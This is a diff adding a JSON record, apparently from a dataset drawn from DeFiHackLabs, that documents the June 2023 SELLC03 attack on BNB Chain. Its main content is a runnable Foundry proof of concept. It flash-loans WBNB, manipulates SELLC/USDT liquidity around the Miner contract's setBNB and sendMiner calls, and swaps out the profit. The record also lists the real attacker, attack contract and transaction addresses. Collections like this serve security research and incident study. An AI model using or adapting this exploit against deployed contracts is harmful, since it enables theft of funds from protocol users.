@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20230601_sellc03",
+  "slug": "sellc03_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "SELLC03",
+  "attack_date": "2023-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x84Be9475051a08ee5364fBA44De7FE83a5eCC4f1#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : unclear US$\n// Attacker : https://bscscan.com/address/0x0060129430df7ea188be3d8818404a2d40896089\n// Attack Contract : https://bscscan.com/address/0x2cc392c0207d080aec0befe5272659d3bb8a7052\n// Vulnerable Contract : https://bscscan.com/address/0x84Be9475051a08ee5364fBA44De7FE83a5eCC4f1\n// Attack Tx : https://bscscan.com/tx/0xe968e648b2353cea06fc3da39714fb964b9354a1ee05750a3c5cc118da23444b\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x84Be9475051a08ee5364fBA44De7FE83a5eCC4f1#code\n\n// @Analysis\n// Twitter Guy : https://twitter.com/EoceneSecurity/status/1668468933723328513\n\ninterface Miner {\n    function setBNB(address token, address token1) external payable;\n    function sendMiner(\n        address token\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 SELLC = IERC20(0xa645995e9801F2ca6e2361eDF4c2A138362BADe4);\n    Miner miner = Miner(0x84Be9475051a08ee5364fBA44De7FE83a5eCC4f1);\n    Uni_Pair_V2 SELLC_USDT = Uni_Pair_V2(0x9523B023E1D2C490c65D26fad3691b024d0305D7);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    IDPPOracle oracle = IDPPOracle(0x6098A5638d8D7e9Ed2f952d35B2b67c34EC6B476);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 29_005_754);\n        cheats.label(address(WBNB), \"WBNB\");\n        cheats.label(address(USDT), \"USDT\");\n        cheats.label(address(SELLC), \"SELLC\");\n        cheats.label(address(SELLC_USDT), \"SELLC_USDT\");\n        cheats.label(address(Router), \"Router\");\n        WBNB.approve(address(Router), type(uint256).max);\n        USDT.approve(address(Router), type(uint256).max);\n        SELLC.approve(address(Router), type(uint256).max);\n        SELLC_USDT.approve(address(Router), type(uint256).max);\n    }\n\n    function testExploit() public {\n        miner.setBNB{value: 0.01 ether}(address(SELLC), address(USDT));\n        cheats.warp(block.timestamp + 1 * 86_400 + 1);\n        oracle.flashLoan(600 * 1e18, 0, address(this), new bytes(1));\n        emit log_named_decimal_uint(\n            \"[End] Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), WBNB.decimals()\n        );\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(SELLC);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            200 * 1e18, 0, path, address(this), block.timestamp\n        );\n        path[0] = address(SELLC);\n        path[1] = address(USDT);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            SELLC.balanceOf(address(this)) * 1 / 100, 0, path, address(this), block.timestamp\n        );\n        Router.addLiquidity(\n            address(SELLC),\n            address(USDT),\n            SELLC.balanceOf(address(this)),\n            USDT.balanceOf(address(this)),\n            0,\n            0,\n            address(this),\n            block.timestamp\n        ); // add SELLC-USDT Liquidity\n        path[0] = address(WBNB);\n        path[1] = address(SELLC);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            400 * 1e18, 0, path, address(this), block.timestamp\n        );\n        miner.sendMiner(address(SELLC));\n        Router.removeLiquidity(\n            address(SELLC), address(USDT), SELLC_USDT.balanceOf(address(this)), 0, 0, address(this), block.timestamp\n        ); // remove SELLC-USDT Liquidity\n        path[0] = address(SELLC);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            SELLC.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n        WBNB.transfer(address(oracle), 600 * 1e18);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-06/SELLC03_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/EoceneSecurity/status/1668468933723328513"
+    ]
+  }
+}
